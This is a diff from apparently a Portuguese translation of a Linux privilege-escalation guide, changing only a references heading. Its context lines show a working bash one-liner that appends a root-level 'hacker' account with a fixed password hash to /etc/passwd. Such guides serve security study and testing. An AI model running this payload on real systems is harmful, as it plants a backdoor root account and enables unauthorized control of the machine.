@@ -129,7 +129,7 @@ O payload final depende de um alvo que aceite o hash `crypt` gerado: o `mkpasswd
 ```bash
 echo hacker:$((mkpasswd -m SHA-512 myhackerpass || openssl passwd -1 -salt mysalt myhackerpass || echo '$1$mysalt$7DTZJIc9s6z60L6aj0Sui.') 2>/dev/null):0:0::/:/bin/bash >> /etc/passwd
 ```
-## References
+## <span class="translation-source-anchor" id="references"></span>Referências
 
 - [1] [O builtin Set (Manual de Referência do Bash)](https://www.gnu.org/s/bash/manual/html_node/The-Set-Builtin.html)
 - [2] [setresuid(2) — página de manual do Linux](https://man7.org/linux/man-pages/man2/setresuid.2.html)
